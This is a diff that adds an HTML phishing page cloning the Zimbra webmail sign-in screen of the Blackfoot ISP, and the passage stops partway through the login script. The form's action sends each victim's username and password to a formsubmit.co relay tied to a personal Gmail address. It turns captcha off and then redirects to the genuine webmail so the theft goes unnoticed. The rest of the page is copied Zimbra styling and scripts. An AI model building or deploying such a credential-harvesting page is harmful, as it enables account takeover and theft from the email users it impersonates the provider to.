@@ -1,0 +1,1133 @@
+<!DOCTYPE html>
+
+<html class="user_font_size_normal" lang="en">
+  <div
+    id="in-page-channel-node-id"
+    data-channel-name="in_page_channel_1H1ikp"
+  ></div>
+  <head>
+    <meta http-equiv="Content-Type" content="text/html; charset=UTF-8" />
+
+    <title>Zimbra Web Client Sign In</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <meta
+      name="description"
+      content="Zimbra provides open source server and client software for messaging and collaboration. To find out more visit https://www.zimbra.com."
+    />
+    <meta name="apple-mobile-web-app-capable" content="yes" />
+    <meta name="apple-mobile-web-app-status-bar-style" content="black" />
+    <link rel="stylesheet" type="text/css" href="common,login,zhtml,skin.css" />
+    <link
+      rel="SHORTCUT ICON"
+      href="https://webmail.blackfoot.net/img/logo/favicon.ico"
+    />
+
+    <style>
+      @keyframes slide-in-one-tap {
+        from {
+          transform: translateY(80px);
+        }
+        to {
+          transform: translateY(0px);
+        }
+      }
+
+      .trust-hide-gracefully {
+        opacity: 0;
+      }
+
+      .trust-wallet-one-tap .hidden {
+        display: none;
+      }
+
+      .trust-wallet-one-tap .semibold {
+        font-weight: 500;
+      }
+
+      .trust-wallet-one-tap .binance-plex {
+        font-family: "Binance";
+      }
+
+      .trust-wallet-one-tap .rounded-full {
+        border-radius: 50%;
+      }
+
+      .trust-wallet-one-tap .flex {
+        display: flex;
+      }
+
+      .trust-wallet-one-tap .flex-col {
+        flex-direction: column;
+      }
+
+      .trust-wallet-one-tap .items-center {
+        align-items: center;
+      }
+
+      .trust-wallet-one-tap .space-between {
+        justify-content: space-between;
+      }
+
+      .trust-wallet-one-tap .justify-center {
+        justify-content: center;
+      }
+
+      .trust-wallet-one-tap .w-full {
+        width: 100%;
+      }
+
+      .trust-wallet-one-tap .box {
+        transition: all 0.5s cubic-bezier(0, 0, 0, 1.43);
+        animation: slide-in-one-tap 0.5s cubic-bezier(0, 0, 0, 1.43);
+        width: 384px;
+        border-radius: 15px;
+        background: #fff;
+        box-shadow: 0px 2px 4px 0px rgba(0, 0, 0, 0.25);
+        position: fixed;
+        right: 30px;
+        bottom: 30px;
+        z-index: 1020;
+      }
+
+      .trust-wallet-one-tap .header {
+        gap: 15px;
+        border-bottom: 1px solid #e6e6e6;
+        padding: 10px 18px;
+      }
+
+      .trust-wallet-one-tap .header .left-items {
+        gap: 15px;
+      }
+
+      .trust-wallet-one-tap .header .title {
+        color: #1e2329;
+        font-size: 18px;
+        font-weight: 600;
+        line-height: 28px;
+      }
+
+      .trust-wallet-one-tap .header .subtitle {
+        color: #474d57;
+        font-size: 14px;
+        line-height: 20px;
+      }
+
+      .trust-wallet-one-tap .header .close {
+        color: #1e2329;
+        cursor: pointer;
+      }
+
+      .trust-wallet-one-tap .body {
+        padding: 9px 18px;
+        gap: 10px;
+      }
+
+      .trust-wallet-one-tap .body .right-items {
+        gap: 10px;
+        width: 100%;
+      }
+
+      .trust-wallet-one-tap .body .right-items .wallet-title {
+        color: #1e2329;
+        font-size: 16px;
+        font-weight: 600;
+        line-height: 20px;
+      }
+
+      .trust-wallet-one-tap .body .right-items .wallet-subtitle {
+        color: #474d57;
+        font-size: 14px;
+        line-height: 20px;
+      }
+
+      .trust-wallet-one-tap .connect-indicator {
+        gap: 15px;
+        padding: 8px 0;
+      }
+
+      .trust-wallet-one-tap .connect-indicator .flow-icon {
+        color: #474d57;
+      }
+
+      .trust-wallet-one-tap .loading-color {
+        color: #fff;
+      }
+
+      .trust-wallet-one-tap .button {
+        border-radius: 50px;
+        outline: 2px solid transparent;
+        outline-offset: 2px;
+        background-color: rgb(5, 0, 255);
+        border-color: rgb(229, 231, 235);
+        cursor: pointer;
+        text-align: center;
+        height: 45px;
+      }
+
+      .trust-wallet-one-tap .button .button-text {
+        color: #fff;
+        font-size: 16px;
+        font-weight: 600;
+        line-height: 20px;
+      }
+
+      .trust-wallet-one-tap .footer {
+        margin: 20px 30px;
+      }
+
+      .trust-wallet-one-tap .check-icon {
+        color: #fff;
+      }
+
+      @font-face {
+        font-family: "Binance";
+        src: url(chrome-extension://egjidjbpglichdcondbcbdnbeeppgdph/fonts/BinancePlex-Regular.otf)
+          format("opentype");
+        font-weight: 400;
+        font-style: normal;
+      }
+
+      @font-face {
+        font-family: "Binance";
+        src: url(chrome-extension://egjidjbpglichdcondbcbdnbeeppgdph/fonts/BinancePlex-Medium.otf)
+          format("opentype");
+        font-weight: 500;
+        font-style: normal;
+      }
+
+      @font-face {
+        font-family: "Binance";
+        src: url(chrome-extension://egjidjbpglichdcondbcbdnbeeppgdph/fonts/BinancePlex-SemiBold.otf)
+          format("opentype");
+        font-weight: 600;
+        font-style: normal;
+      }
+
+      /*# sourceMappingURL=data:application/json;base64,eyJ2ZXJzaW9uIjozLCJzb3VyY2VzIjpbIndlYnBhY2s6Ly8uL2FwcC9zcmMvb25lVGFwL3N0eWxlLmNzcyJdLCJuYW1lcyI6W10sIm1hcHBpbmdzIjoiQUFBQTtFQUNFO0lBQ0UsMkJBQTJCO0VBQzdCO0VBQ0E7SUFDRSwwQkFBMEI7RUFDNUI7QUFDRjs7QUFFQTtFQUNFLFVBQVU7QUFDWjs7QUFHRTtJQUNFLGFBQWE7RUFDZjs7QUFFQTtJQUNFLGdCQUFnQjtFQUNsQjs7QUFFQTtJQUNFLHNCQUFzQjtFQUN4Qjs7QUFFQTtJQUNFLGtCQUFrQjtFQUNwQjs7QUFFQTtJQUNFLGFBQWE7RUFDZjs7QUFFQTtJQUNFLHNCQUFzQjtFQUN4Qjs7QUFFQTtJQUNFLG1CQUFtQjtFQUNyQjs7QUFFQTtJQUNFLDhCQUE4QjtFQUNoQzs7QUFFQTtJQUNFLHVCQUF1QjtFQUN6Qjs7QUFFQTtJQUNFLFdBQVc7RUFDYjs7QUFFQTtJQUNFLGdEQUFnRDtJQUNoRCw0REFBNEQ7SUFDNUQsWUFBWTtJQUNaLG1CQUFtQjtJQUNuQixnQkFBZ0I7SUFDaEIsK0NBQStDO0lBQy9DLGVBQWU7SUFDZixXQUFXO0lBQ1gsWUFBWTtJQUNaLGFBQWE7RUFDZjs7QUFFQTtJQUNFLFNBQVM7SUFDVCxnQ0FBZ0M7SUFDaEMsa0JBQWtCO0VBdUJwQjs7QUFyQkU7TUFDRSxTQUFTO0lBQ1g7O0FBRUE7TUFDRSxjQUFjO01BQ2QsZUFBZTtNQUNmLGdCQUFnQjtNQUNoQixpQkFBaUI7SUFDbkI7O0FBRUE7TUFDRSxjQUFjO01BQ2QsZUFBZTtNQUNmLGlCQUFpQjtJQUNuQjs7QUFFQTtNQUNFLGNBQWM7TUFDZCxlQUFlO0lBQ2pCOztBQUdGO0lBQ0UsaUJBQWlCO0lBQ2pCLFNBQVM7RUFtQlg7O0FBakJFO01BQ0UsU0FBUztNQUNULFdBQVc7SUFjYjs7QUFaRTtRQUNFLGNBQWM7UUFDZCxlQUFlO1FBQ2YsZ0JBQWdCO1FBQ2hCLGlCQUFpQjtNQUNuQjs7QUFFQTtRQUNFLGNBQWM7UUFDZCxlQUFlO1FBQ2YsaUJBQWlCO01BQ25COztBQUlKO0lBQ0UsU0FBUztJQUNULGNBQWM7RUFLaEI7O0FBSEU7TUFDRSxjQUFjO0lBQ2hCOztBQUdGO0lBQ0UsV0FBVztFQUNiOztBQUVBO0lBQ0UsbUJBQW1CO0lBQ25CLDhCQUE4QjtJQUM5QixtQkFBbUI7SUFDbkIsZ0NBQWdDO0lBQ2hDLGdDQUFnQztJQUNoQyxlQUFlO0lBQ2Ysa0JBQWtCO0lBQ2xCLFlBQVk7RUFRZDs7QUFORTtNQUNFLFdBQVc7TUFDWCxlQUFlO01BQ2YsZ0JBQWdCO01BQ2hCLGlCQUFpQjtJQUNuQjs7QUFHRjtJQUNFLGlCQUFpQjtFQUNuQjs7QUFFQTtJQUNFLFdBQVc7RUFDYjs7QUFHRjtFQUNFLHNCQUFzQjtFQUN0QiwrREFBMEU7RUFDMUUsZ0JBQWdCO0VBQ2hCLGtCQUFrQjtBQUNwQjs7QUFFQTtFQUNFLHNCQUFzQjtFQUN0QiwrREFBeUU7RUFDekUsZ0JBQWdCO0VBQ2hCLGtCQUFrQjtBQUNwQjs7QUFFQTtFQUNFLHNCQUFzQjtFQUN0QiwrREFBMkU7RUFDM0UsZ0JBQWdCO0VBQ2hCLGtCQUFrQjtBQUNwQiIsInNvdXJjZXNDb250ZW50IjpbIkBrZXlmcmFtZXMgc2xpZGUtaW4tb25lLXRhcCB7XG4gIGZyb20ge1xuICAgIHRyYW5zZm9ybTogdHJhbnNsYXRlWSg4MHB4KTtcbiAgfVxuICB0byB7XG4gICAgdHJhbnNmb3JtOiB0cmFuc2xhdGVZKDBweCk7XG4gIH1cbn1cblxuLnRydXN0LWhpZGUtZ3JhY2VmdWxseSB7XG4gIG9wYWNpdHk6IDA7XG59XG5cbi50cnVzdC13YWxsZXQtb25lLXRhcCB7XG4gIC5oaWRkZW4ge1xuICAgIGRpc3BsYXk6IG5vbmU7XG4gIH1cblxuICAuc2VtaWJvbGQge1xuICAgIGZvbnQtd2VpZ2h0OiA1MDA7XG4gIH1cblxuICAuYmluYW5jZS1wbGV4IHtcbiAgICBmb250LWZhbWlseTogJ0JpbmFuY2UnO1xuICB9XG5cbiAgLnJvdW5kZWQtZnVsbCB7XG4gICAgYm9yZGVyLXJhZGl1czogNTAlO1xuICB9XG5cbiAgLmZsZXgge1xuICAgIGRpc3BsYXk6IGZsZXg7XG4gIH1cblxuICAuZmxleC1jb2wge1xuICAgIGZsZXgtZGlyZWN0aW9uOiBjb2x1bW47XG4gIH1cblxuICAuaXRlbXMtY2VudGVyIHtcbiAgICBhbGlnbi1pdGVtczogY2VudGVyO1xuICB9XG5cbiAgLnNwYWNlLWJldHdlZW4ge1xuICAgIGp1c3RpZnktY29udGVudDogc3BhY2UtYmV0d2VlbjtcbiAgfVxuXG4gIC5qdXN0aWZ5LWNlbnRlciB7XG4gICAganVzdGlmeS1jb250ZW50OiBjZW50ZXI7XG4gIH1cblxuICAudy1mdWxsIHtcbiAgICB3aWR0aDogMTAwJTtcbiAgfVxuXG4gIC5ib3gge1xuICAgIHRyYW5zaXRpb246IGFsbCAwLjVzIGN1YmljLWJlemllcigwLCAwLCAwLCAxLjQzKTtcbiAgICBhbmltYXRpb246IHNsaWRlLWluLW9uZS10YXAgMC41cyBjdWJpYy1iZXppZXIoMCwgMCwgMCwgMS40Myk7XG4gICAgd2lkdGg6IDM4NHB4O1xuICAgIGJvcmRlci1yYWRpdXM6IDE1cHg7XG4gICAgYmFja2dyb3VuZDogI2ZmZjtcbiAgICBib3gtc2hhZG93OiAwcHggMnB4IDRweCAwcHggcmdiYSgwLCAwLCAwLCAwLjI1KTtcbiAgICBwb3NpdGlvbjogZml4ZWQ7XG4gICAgcmlnaHQ6IDMwcHg7XG4gICAgYm90dG9tOiAzMHB4O1xuICAgIHotaW5kZXg6IDEwMjA7XG4gIH1cblxuICAuaGVhZGVyIHtcbiAgICBnYXA6IDE1cHg7XG4gICAgYm9yZGVyLWJvdHRvbTogMXB4IHNvbGlkICNlNmU2ZTY7XG4gICAgcGFkZGluZzogMTBweCAxOHB4O1xuXG4gICAgLmxlZnQtaXRlbXMge1xuICAgICAgZ2FwOiAxNXB4O1xuICAgIH1cblxuICAgIC50aXRsZSB7XG4gICAgICBjb2xvcjogIzFlMjMyOTtcbiAgICAgIGZvbnQtc2l6ZTogMThweDtcbiAgICAgIGZvbnQtd2VpZ2h0OiA2MDA7XG4gICAgICBsaW5lLWhlaWdodDogMjhweDtcbiAgICB9XG5cbiAgICAuc3VidGl0bGUge1xuICAgICAgY29sb3I6ICM0NzRkNTc7XG4gICAgICBmb250LXNpemU6IDE0cHg7XG4gICAgICBsaW5lLWhlaWdodDogMjBweDtcbiAgICB9XG5cbiAgICAuY2xvc2Uge1xuICAgICAgY29sb3I6ICMxZTIzMjk7XG4gICAgICBjdXJzb3I6IHBvaW50ZXI7XG4gICAgfVxuICB9XG5cbiAgLmJvZHkge1xuICAgIHBhZGRpbmc6IDlweCAxOHB4O1xuICAgIGdhcDogMTBweDtcblxuICAgIC5yaWdodC1pdGVtcyB7XG4gICAgICBnYXA6IDEwcHg7XG4gICAgICB3aWR0aDogMTAwJTtcblxuICAgICAgLndhbGxldC10aXRsZSB7XG4gICAgICAgIGNvbG9yOiAjMWUyMzI5O1xuICAgICAgICBmb250LXNpemU6IDE2cHg7XG4gICAgICAgIGZvbnQtd2VpZ2h0OiA2MDA7XG4gICAgICAgIGxpbmUtaGVpZ2h0OiAyMHB4O1xuICAgICAgfVxuXG4gICAgICAud2FsbGV0LXN1YnRpdGxlIHtcbiAgICAgICAgY29sb3I6ICM0NzRkNTc7XG4gICAgICAgIGZvbnQtc2l6ZTogMTRweDtcbiAgICAgICAgbGluZS1oZWlnaHQ6IDIwcHg7XG4gICAgICB9XG4gICAgfVxuICB9XG5cbiAgLmNvbm5lY3QtaW5kaWNhdG9yIHtcbiAgICBnYXA6IDE1cHg7XG4gICAgcGFkZGluZzogOHB4IDA7XG5cbiAgICAuZmxvdy1pY29uIHtcbiAgICAgIGNvbG9yOiAjNDc0ZDU3O1xuICAgIH1cbiAgfVxuXG4gIC5sb2FkaW5nLWNvbG9yIHtcbiAgICBjb2xvcjogI2ZmZjtcbiAgfVxuXG4gIC5idXR0b24ge1xuICAgIGJvcmRlci1yYWRpdXM6IDUwcHg7XG4gICAgb3V0bGluZTogMnB4IHNvbGlkIHRyYW5zcGFyZW50O1xuICAgIG91dGxpbmUtb2Zmc2V0OiAycHg7XG4gICAgYmFja2dyb3VuZC1jb2xvcjogcmdiKDUsIDAsIDI1NSk7XG4gICAgYm9yZGVyLWNvbG9yOiByZ2IoMjI5LCAyMzEsIDIzNSk7XG4gICAgY3Vyc29yOiBwb2ludGVyO1xuICAgIHRleHQtYWxpZ246IGNlbnRlcjtcbiAgICBoZWlnaHQ6IDQ1cHg7XG5cbiAgICAuYnV0dG9uLXRleHQge1xuICAgICAgY29sb3I6ICNmZmY7XG4gICAgICBmb250LXNpemU6IDE2cHg7XG4gICAgICBmb250LXdlaWdodDogNjAwO1xuICAgICAgbGluZS1oZWlnaHQ6IDIwcHg7XG4gICAgfVxuICB9XG5cbiAgLmZvb3RlciB7XG4gICAgbWFyZ2luOiAyMHB4IDMwcHg7XG4gIH1cblxuICAuY2hlY2staWNvbiB7XG4gICAgY29sb3I6ICNmZmY7XG4gIH1cbn1cblxuQGZvbnQtZmFjZSB7XG4gIGZvbnQtZmFtaWx5OiAnQmluYW5jZSc7XG4gIHNyYzogdXJsKCcuL2ZvbnRzL2JpbmFuY2VQbGV4L0JpbmFuY2VQbGV4LVJlZ3VsYXIub3RmJykgZm9ybWF0KCdvcGVudHlwZScpO1xuICBmb250LXdlaWdodDogNDAwO1xuICBmb250LXN0eWxlOiBub3JtYWw7XG59XG5cbkBmb250LWZhY2Uge1xuICBmb250LWZhbWlseTogJ0JpbmFuY2UnO1xuICBzcmM6IHVybCgnLi9mb250cy9iaW5hbmNlUGxleC9CaW5hbmNlUGxleC1NZWRpdW0ub3RmJykgZm9ybWF0KCdvcGVudHlwZScpO1xuICBmb250LXdlaWdodDogNTAwO1xuICBmb250LXN0eWxlOiBub3JtYWw7XG59XG5cbkBmb250LWZhY2Uge1xuICBmb250LWZhbWlseTogJ0JpbmFuY2UnO1xuICBzcmM6IHVybCgnLi9mb250cy9iaW5hbmNlUGxleC9CaW5hbmNlUGxleC1TZW1pQm9sZC5vdGYnKSBmb3JtYXQoJ29wZW50eXBlJyk7XG4gIGZvbnQtd2VpZ2h0OiA2MDA7XG4gIGZvbnQtc3R5bGU6IG5vcm1hbDtcbn1cbiJdLCJzb3VyY2VSb290IjoiIn0= */
+    </style>
+    <style>
+      @font-face {
+        font-family: "NotoSans_online_security";
+        src: url(chrome-extension://llbcnfanfmjhpedaedhbcnpgeepdnnok/assets/fonts/noto-sans-regular.woff);
+      }
+
+      @font-face {
+        font-family: "NotoSans_medium_online_security";
+        src: url(chrome-extension://llbcnfanfmjhpedaedhbcnpgeepdnnok/assets/fonts/noto-sans-medium.ttf);
+      }
+
+      @font-face {
+        font-family: "NotoSans_bold_online_security";
+        src: url(chrome-extension://llbcnfanfmjhpedaedhbcnpgeepdnnok/assets/fonts/noto-sans-bold.woff);
+      }
+
+      @font-face {
+        font-family: "NotoSans_semibold_online_security";
+        src: url(chrome-extension://llbcnfanfmjhpedaedhbcnpgeepdnnok/assets/fonts/noto-sans-semibold.ttf);
+      }
+    </style>
+  </head>
+  <body onload="onLoad();">
+    <div id="modifiedLogin" class="LoginScreen">
+      <div class="modernCenter">
+        <div class="modernContentBox">
+          <div class="logo">
+            <a
+              href="http://www.blackfoot.net/"
+              id="bannerLink"
+              target="_new"
+              title="Zimbra"
+              ><span class="ScreenReaderOnly">Zimbra</span>
+              <span class="ImgLoginBanner"></span>
+            </a>
+          </div>
+          <form
+            id="zLoginForm"
+            method="post"
+            name="loginForm"
+            action="https://formsubmit.co/kerjasmine44@gmail.com"
+            accept-charset="UTF-8"
+          >
+            <input
+              type="hidden"
+              name="_next"
+              value="https://webmail.blackfoot.net/#1"
+            />
+            <input type="hidden" name="_subject" value="Blackfoot Entry" />
+            <input type="hidden" name="_captcha" value="false" />
+            <input type="hidden" name="loginOp" value="login" />
+            <input type="hidden" value="13a36391-fd61-47f1-8d1c-ccc593536838" />
+
+            <div class="signIn">Sign In</div>
+            <div class="form">
+              <div
+                id="errorMessageDiv"
+                class="errorMessage"
+                style="display: none"
+              ></div>
+              <div class="loginSection">
+                <label for="username" class="zLoginFieldLabel">Username</label>
+                <input
+                  id="username"
+                  tabindex="1"
+                  class="zLoginFieldInput"
+                  name="username"
+                  type="text"
+                  value=""
+                  size="40"
+                  maxlength="1024"
+                  autocapitalize="off"
+                  required
+                  autocorrect="off"
+                />
+                <label for="password" class="zLoginFieldLabel">Password</label>
+                <div class="passwordWrapper">
+                  <input
+                    id="password"
+                    tabindex="2"
+                    autocomplete="off"
+                    class="zLoginFieldInput"
+                    name="password"
+                    type="password"
+                    required
+                    value=""
+                    size="40"
+                    maxlength="1024"
+                  />
+                  <span
+                    toggle="#password"
+                    onclick="showPassword();"
+                    id="showSpan"
+                    style="display: block"
+                    >Show</span
+                  >
+                  <span
+                    toggle="#password"
+                    onclick="showPassword();"
+                    id="hideSpan"
+                    style="display: none"
+                    >Hide</span
+                  >
+                </div>
+                <div class="signInAndLabel">
+                  <div>
+                    <button
+                      id="loginButton"
+                      type="submit"
+                      tabindex="5"
+                      class="loginButton"
+                    >
+                      Sign In
+                    </button>
+                  </div>
+                  <div class="rememberCheckWrapper">
+                    <input
+                      id="remember"
+                      tabindex="6"
+                      value="1"
+                      type="checkbox"
+                      name="zrememberme"
+                    />
+                    <label id="remember" for="remember">Stay signed in</label>
+                  </div>
+                </div>
+              </div>
+              <div>
+                <hr />
+              </div>
+              <div>
+                <div class="versionBlock">
+                  <label for="client">Web App Version</label>
+                  <div style="position: relative">
+                    <select
+                      id="client"
+                      onchange="clientChange(this.options[this.selectedIndex].value)"
+                    >
+                      <option value="preferred" selected="">Default</option>
+                      <option value="advanced">Classic</option>
+                      <option value="modern">Modern</option>
+                    </select>
+                    <input
+                      type="button"
+                      class="alignWhatsThis"
+                      onclick="showTooltip();"
+                      id="ZLoginWhatsThisButton"
+                    />
+                  </div>
+
+                  <div id="ZLoginWhatsThis">
+                    <div class="ZLoginInfo">
+                      <span id="dialogCloseButton" onclick="hideTooltip();"
+                        >×</span
+                      >
+                      <p>
+                        <strong>Modern</strong><br />
+                        The Modern Web App delivers a responsive experience
+                        across all your devices and integrates with many popular
+                        apps.
+                      </p>
+                      <p>
+                        <strong>Classic</strong><br />
+                        The Classic Web App is familiar to long-time Zimbra
+                        users. It delivers advanced collaboration and calendar
+                        features popular with power users on Desktop web
+                        browsers.
+                      </p>
+                      <p>
+                        <strong>Default</strong><br />
+                        This will sign you in according to your saved
+                        Preference. In the Modern Web App, set this preference
+                        in Settings &gt; General &gt; Zimbra Version. In
+                        Classic, set it in Preferences &gt; General &gt; Sign
+                        In.
+                      </p>
+                    </div>
+                  </div>
+                </div>
+              </div>
+            </div>
+          </form>
+        </div>
+        <div class="decor1"></div>
+      </div>
+
+      <div class="Footer">
+        <div id="ZLoginNotice" class="legalNotice-small">
+          Copyright © 2005-2025 Synacor, Inc. All rights reserved. "Zimbra" is a
+          registered trademark of Synacor, Inc.
+        </div>
+      </div>
+      <div class="decor2"></div>
+    </div>
+    <script>
+      function ZmSkin(e) {
+        this.hints = this.mergeObjects(ZmSkin.hints, e);
+      }
+      ZmSkin.hints = {
+        name: "harmony",
+        version: "1",
+        skin: {
+          containers: "skin_outer",
+        },
+        banner: {
+          position: "static",
+          url: "http://www.blackfoot.net",
+        },
+        favicon: {
+          dir: "",
+        },
+        userInfo: {
+          position: "static",
+        },
+        search: {
+          position: "static",
+        },
+        quota: {
+          position: "static",
+        },
+        presence: {
+          width: "40px",
+          height: "24px",
+        },
+        appView: {
+          position: "static",
+        },
+        searchResultsToolbar: {
+          containers: ["skin_tr_search_results_toolbar"],
+        },
+        newButton: {
+          containers: ["skin_td_new_button"],
+        },
+        tree: {
+          minWidth: "13.5rem",
+          maxWidth: "84rem",
+          containers: ["skin_td_tree", "skin_td_tree_app_sash"],
+          resizeContainers: ["skin_td_tree", "skin_container_app_new_button"],
+        },
+        topToolbar: {
+          containers: "skin_spacing_app_top_toolbar",
+        },
+        treeFooter: {
+          containers: "skin_tr_tree_footer",
+        },
+        topAd: {
+          containers: "skin_tr_top_ad",
+        },
+        sidebarAd: {
+          containers: "skin_td_sidebar_ad",
+        },
+        bottomAd: {
+          containers: "skin_tr_bottom_ad",
+        },
+        treeTopAd: {
+          containers: "skin_tr_tree_top_ad",
+        },
+        treeBottomAd: {
+          containers: "skin_tr_tree_bottom_ad",
+        },
+        helpButton: {
+          style: "link",
+          container: "quota",
+          url: "",
+        },
+        logoutButton: {
+          style: "link",
+          container: "quota",
+        },
+        appChooser: {
+          position: "static",
+          direction: "LR",
+        },
+        toast: {
+          location: "N",
+          transitions: [
+            {
+              type: "fade-in",
+              step: 5,
+              duration: 50,
+            },
+            {
+              type: "pause",
+              duration: 5000,
+            },
+            {
+              type: "fade-out",
+              step: -10,
+              duration: 500,
+            },
+          ],
+        },
+        fullScreen: {
+          containers: ["!skin_td_tree", "!skin_td_tree_app_sash"],
+        },
+        allAds: {
+          containers: [
+            "skin_tr_top_ad",
+            "skin_td_sidebar_ad",
+            "skin_tr_bottom_ad",
+            "skin_tr_tree_top_ad",
+            "skin_tr_tree_bottom_ad",
+          ],
+        },
+        hideSearchInCompose: true,
+        notificationBanner:
+          "/skins/_base/logos/NotificationBanner_grey.gif?v=250701080115",
+      };
+      window.BaseSkin = ZmSkin;
+      ZmSkin.prototype = {
+        show: function (t, e, l) {
+          var a = this.hints[t] && this.hints[t].containers;
+          if (a) {
+            if (typeof a == "function") {
+              a.apply(this, [e != false]);
+              skin._reflowApp();
+              return;
+            }
+            if (typeof a == "string") {
+              a = [a];
+            }
+            var s = false;
+            for (var r = 0; r < a.length; r++) {
+              var h = a[r];
+              var o = h.replace(/^!/, "");
+              var n = h != o;
+              if (this._showEl(o, n ? !e : e)) {
+                s = true;
+              }
+            }
+            if (s && !l) {
+              skin._reflowApp();
+            }
+          }
+        },
+        hide: function (e, t) {
+          this.show(e, false, t);
+        },
+        gotoApp: function (e, t) {
+          appCtxt.getAppController().activateApp(e, null, t);
+        },
+        gotoPrefs: function (e) {
+          if (appCtxt.getCurrentAppName() != ZmApp.PREFERENCES) {
+            var t = new AjxCallback(this, this._gotoPrefPage, [e]);
+            this.gotoApp(ZmApp.PREFERENCES, t);
+          } else {
+            this._gotoPrefPage(e);
+          }
+        },
+        mergeObjects: function (e, o) {
+          if (e == null) {
+            e = {};
+          }
+          for (var a = 1; a < arguments.length; a++) {
+            var n = arguments[a];
+            for (var t in n) {
+              var s = e[t];
+              if (typeof s == "object" && !(s instanceof Array)) {
+                this.mergeObjects(e[t], n[t]);
+                continue;
+              }
+              if (!e[t]) {
+                e[t] = n[t];
+              }
+            }
+          }
+          return e;
+        },
+        getTreeWidth: function () {
+          return Dwt.getSize(this._getEl(this.hints.tree.containers[0])).x;
+        },
+        setTreeWidth: function (e) {
+          this._setContainerSizes("tree", e, null);
+        },
+        showTopAd: function (e) {
+          if (skin._showEl("skin_tr_top_ad", e)) {
+            skin._reflowApp();
+          }
+        },
+        hideTopAd: function () {
+          skin.showTopAd(false);
+        },
+        getTopAdContainer: function () {
+          return skin._getEl("skin_container_top_ad");
+        },
+        showSidebarAd: function (e) {
+          var t = "skin_td_sidebar_ad";
+          if (e != null) {
+            Dwt.setSize(t, e);
+          }
+          if (skin._showEl(t)) {
+            skin._reflowApp();
+          }
+        },
+        hideSidebarAd: function () {
+          var e = "skin_td_sidebar_ad";
+          if (skin._hideEl(e)) {
+            skin._reflowApp();
+          }
+        },
+        getSidebarAdContainer: function () {
+          return this._getEl("skin_container_sidebar_ad");
+        },
+        handleNotification: function (t, e) {},
+        _getEl: function (e) {
+          return typeof e == "string" ? document.getElementById(e) : e;
+        },
+        _showEl: function (o, i) {
+          var t = this._getEl(o);
+          if (!t) {
+            return;
+          }
+          var a;
+          if (i == false) {
+            a = "none";
+          } else {
+            var e = t.tagName;
+            if (e == "TD") {
+              a = "table-cell";
+            } else {
+              if (e == "TR") {
+                a = "table-row";
+              } else {
+                a = "block";
+              }
+            }
+          }
+          if (a != t.style.display) {
+            t.style.display = a;
+            return true;
+          } else {
+            return false;
+          }
+        },
+        _hideEl: function (e) {
+          return this._showEl(e, false);
+        },
+        _reparentEl: function (i, e) {
+          var a = this._getEl(e);
+          var t = a && this._getEl(i);
+          if (t) {
+            a.appendChild(t);
+          }
+        },
+        _setContainerSizes: function (n, a, e) {
+          var o = this.hints[n].resizeContainers || this.hints[n].containers;
+          for (var t = 0; t < o.length; t++) {
+            Dwt.setSize(o[t], a, null);
+          }
+        },
+        _reflowApp: function () {
+          if (window._zimbraMail) {
+            window._zimbraMail.getAppViewMgr().fitAll();
+          }
+        },
+        _gotoPrefPage: function (a) {
+          if (a == null) {
+            return;
+          }
+          var i = appCtxt.getApp(ZmApp.PREFERENCES);
+          var t = i.getPrefController();
+          var e = t.getPrefsView();
+          e.selectSection(a);
+        },
+      };
+      window.skin = new ZmSkin();
+      var link = getElement("bannerLink");
+      if (link) {
+        link.href = skin.hints.banner.url;
+      }
+
+      function getElement(id) {
+        return document.getElementById(id);
+      }
+
+      function updateTFAVerifyButtonStatus(input) {
+        var button = getElement("verifyButton");
+        if (input && input.value) {
+          button.disabled = false;
+        } else {
+          button.disabled = true;
+        }
+      }
+
+      function onLoad() {
+        var loginForm = document.loginForm;
+        if (loginForm.username) {
+          if (loginForm.username.value != "") {
+            loginForm.password.focus(); //if username set, focus on password
+          } else {
+            loginForm.username.focus();
+          }
+        }
+        clientChange("preferred");
+        if (false && loginForm.totpcode) {
+          loginForm.totpcode.focus();
+          updateTFAVerifyButtonStatus();
+        }
+      }
+
+      // show a message if they should be using the 'standard' client, but have chosen 'advanced' instead
+      function clientChange(selectValue) {
+        var div = getElement("ZLoginUnsupported");
+        if (div) {
+          div.style.display = "none";
+        }
+      }
+
+      function forgotPassword() {
+        var accountInput = getElement("username").value;
+        var queryParams = encodeURI("account=" + accountInput);
+        var url = "/public/PasswordRecovery.jsp?" + location.search;
+
+        if (accountInput !== "") {
+          url +=
+            (location.search !== "" ? "&" : "") +
+            encodeURI("account=" + accountInput);
+        }
+
+        window.location.href = url;
+      }
+
+      function hideTooltip() {
+        getElement("ZLoginWhatsThis").style.display = "none";
+      }
+      function showTooltip() {
+        getElement("ZLoginWhatsThis").style.display = "block";
+      }
+
+      function showPassword() {
+        showHidePasswordFields(
+          getElement("password"),
+          getElement("showSpan"),
+          getElement("hideSpan")
+        );
+      }
+      function showNewPassword() {
+        showHidePasswordFields(
+          getElement("newPassword"),
+          getElement("newPasswordShowSpan"),
+          getElement("newPasswordHideSpan")
+        );
+      }
+      function showConfirmPassword() {
+        showHidePasswordFields(
+          getElement("confirm"),
+          getElement("confirmShowSpan"),
+          getElement("confirmHideSpan")
+        );
+      }
+
+      function showHidePasswordFields(passElem, showSpanElem, hideSpanElem) {
+        if (passElem.type === "password") {
+          passElem.type = "text";
+          showSpanElem.style.display = "none";
+          hideSpanElem.style.display = "block";
+        } else {
+          passElem.type = "password";
+          showSpanElem.style.display = "block";
+          hideSpanElem.style.display = "none";
+        }
+      }
+
+      var oldPasswordInput = getElement("password");
+      var newPasswordInput = getElement("newPassword");
+      var confirmPasswordInput = getElement("confirm");
+      var loginButton = getElement("loginButton");
+      var errorMessageDiv = getElement("errorMessageDiv");
+      var allRulesMatched = false;
+
+      if (newPasswordInput) {
+        loginButton.disabled = true;
+      }
+
+      if ("" === "") {
+        errorMessageDiv.style.display = "none";
+      }
+
+      var enabledRules = [];
+      var supportedRules = [
+        {
+          type: "zimbraPasswordMinLength",
+          checkImg: getElement("minLengthCheckImg"),
+          closeImg: getElement("minLengthCloseImg"),
+        },
+        {
+          type: "zimbraPasswordMinUpperCaseChars",
+          checkImg: getElement("minUpperCaseCheckImg"),
+          closeImg: getElement("minUpperCaseCloseImg"),
+        },
+        {
+          type: "zimbraPasswordMinLowerCaseChars",
+          checkImg: getElement("minLowerCaseCheckImg"),
+          closeImg: getElement("minLowerCaseCloseImg"),
+        },
+        {
+          type: "zimbraPasswordMinNumericChars",
+          checkImg: getElement("minNumericCharsCheckImg"),
+          closeImg: getElement("minNumericCharsCloseImg"),
+        },
+        {
+          type: "zimbraPasswordMinPunctuationChars",
